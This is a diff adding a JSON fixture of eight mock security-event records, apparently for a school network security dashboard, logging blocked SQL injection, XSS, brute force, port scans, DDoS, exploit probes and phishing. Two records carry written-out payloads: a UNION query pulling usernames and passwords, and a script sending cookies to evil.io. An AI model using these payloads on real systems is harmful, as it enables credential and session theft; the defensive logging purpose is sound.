@@ -1,0 +1,10 @@
+[
+  { "id": 8, "ts": "2026-11-12T03:47:12.000Z", "type": "sqli", "ruleId": "R-SQL-001", "ruleName": "UNION 联合查询注入", "severity": "高危", "sourceIp": "45.83.121.77", "target": "/api/tickets?q=", "payload": "' UNION SELECT username,password FROM users--", "action": "blocked" },
+  { "id": 7, "ts": "2026-11-11T21:12:44.000Z", "type": "xss", "ruleId": "R-XSS-001", "ruleName": "脚本标签注入", "severity": "高危", "sourceIp": "112.4.56.201", "target": "/api/tickets（工单描述）", "payload": "<script>fetch('//evil.io?c='+document.cookie)</script>", "action": "blocked" },
+  { "id": 6, "ts": "2026-11-10T14:03:08.000Z", "type": "bruteforce", "ruleId": "R-AUTH-001", "ruleName": "弱口令爆破防护", "severity": "中危", "sourceIp": "58.211.9.140", "target": "/api/auth/login", "payload": "admin 账号连续 5 次失败触发 10 分钟锁定", "action": "blocked" },
+  { "id": 5, "ts": "2026-11-08T02:26:31.000Z", "type": "scan", "ruleId": "R-FW-001", "ruleName": "端口扫描行为封禁", "severity": "高危", "sourceIp": "91.240.118.33", "target": "出口防火墙", "payload": "对 22/3389/3306 端口高频探测 86 次/10s", "action": "blocked" },
+  { "id": 4, "ts": "2026-11-05T19:41:56.000Z", "type": "ddos", "ruleId": "R-DDS-001", "ruleName": "DDoS 流量清洗", "severity": "高危", "sourceIp": "多源（模拟）", "target": "教育城域网出口", "payload": "SYN Flood 峰值 12.4Gbps，清洗后回源 1.1Gbps", "action": "scrubbed" },
+  { "id": 3, "ts": "2026-11-01T10:15:22.000Z", "type": "exploit", "ruleId": "R-WAF-017", "ruleName": "已知漏洞利用探测", "severity": "中危", "sourceIp": "104.28.219.66", "target": "/admin", "payload": "Struts2-045 探测特征", "action": "blocked" },
+  { "id": 2, "ts": "2026-10-28T23:08:09.000Z", "type": "scan", "ruleId": "R-WAF-009", "ruleName": "敏感目录扫描", "severity": "中危", "sourceIp": "172.104.55.18", "target": "/.git /backup", "payload": "批量探测 .git/备份文件等敏感路径", "action": "blocked" },
+  { "id": 1, "ts": "2026-10-20T08:34:47.000Z", "type": "phishing", "ruleId": "R-MAIL-002", "ruleName": "钓鱼邮件预警", "severity": "中危", "sourceIp": "邮件网关", "target": "全校邮箱", "payload": "仿冒\"网络中心\"发件域的钓鱼链接邮件 3 封，已隔离", "action": "quarantined" }
+]
